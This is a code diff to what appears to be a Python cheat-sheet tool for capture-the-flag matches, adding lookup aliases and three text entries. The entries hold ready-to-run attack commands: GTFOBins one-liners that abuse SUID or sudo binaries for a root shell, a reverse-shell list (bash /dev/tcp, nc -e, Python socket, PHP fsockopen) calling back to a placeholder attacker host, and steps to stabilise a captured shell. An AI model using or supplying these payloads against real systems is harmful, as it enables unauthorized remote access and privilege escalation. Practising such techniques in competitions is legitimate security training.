@@ -26,6 +26,9 @@ ALIASES = {
     "6379": "redis", "redis": "redis",
     "3306": "mysql", "mysql": "mysql",
     "privesc": "privesc", "priv": "privesc", "root": "privesc",
+    "gtfobins": "gtfobins", "gtfo": "gtfobins", "suid": "gtfobins", "sudo": "gtfobins",
+    "shell": "revshell", "revshell": "revshell", "reverse": "revshell",
+    "upgrade": "shellupgrade", "tty": "shellupgrade", "stabilise": "shellupgrade",
     "method": "methodology", "methodology": "methodology", "start": "methodology",
 }
 
@@ -147,6 +150,36 @@ MYSQL (3306)
 1. mysql -h <ip> -u root            (blank/weak password)
 2. nmap -p3306 --script mysql-empty-password,mysql-users,mysql-databases <ip>
 3. With access: show databases; use <db>; select * from users;  (dump creds -> reuse)""",
+
+    "gtfobins": """\
+GTFOBins — abuse a SUID binary or a sudo-allowed binary for root
+(keep an offline copy of gtfobins.github.io before the match)
+Common ones (run the SUID binary, or 'sudo <bin>'):
+  find . -exec /bin/sh -p \\; -quit        # find (SUID) -> root shell
+  vim -c ':!/bin/sh'                       # vim / less / more / man
+  awk 'BEGIN{system("/bin/sh")}'
+  python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'
+  nmap --interactive  then  !sh            # old nmap
+  env /bin/sh -p ; bash -p                 # bash SUID
+  cp /bin/bash /tmp/b; chmod +s /tmp/b     # if you can write SUID
+Check first:  sudo -l   and   find / -perm -4000 2>/dev/null""",
+
+    "revshell": """\
+REVERSE SHELLS  (listener: nc -lvnp 4444 on YOUR box)
+bash:  bash -c 'bash -i >& /dev/tcp/<YOU>/4444 0>&1'
+sh:    sh -i >& /dev/tcp/<YOU>/4444 0>&1
+nc:    nc <YOU> 4444 -e /bin/bash      (or mkfifo variant if -e missing)
+python: python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("<YOU>",4444));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn("/bin/bash")'
+php:   php -r '$s=fsockopen("<YOU>",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+URL-encode it for web RCE. revshells.com has every variant (keep offline).""",
+
+    "shellupgrade": """\
+UPGRADE A DUMB SHELL TO A REAL TTY
+1. python3 -c 'import pty;pty.spawn("/bin/bash")'
+2. Ctrl+Z   (background it)
+3. stty raw -echo; fg        (on your box)   then press Enter twice
+4. export TERM=xterm         (for clear/less/vim)
+Now you have arrows, tab-complete, and Ctrl+C won't kill your shell.""",
 
     "privesc": """\
 LINUX PRIVESC (after a shell)
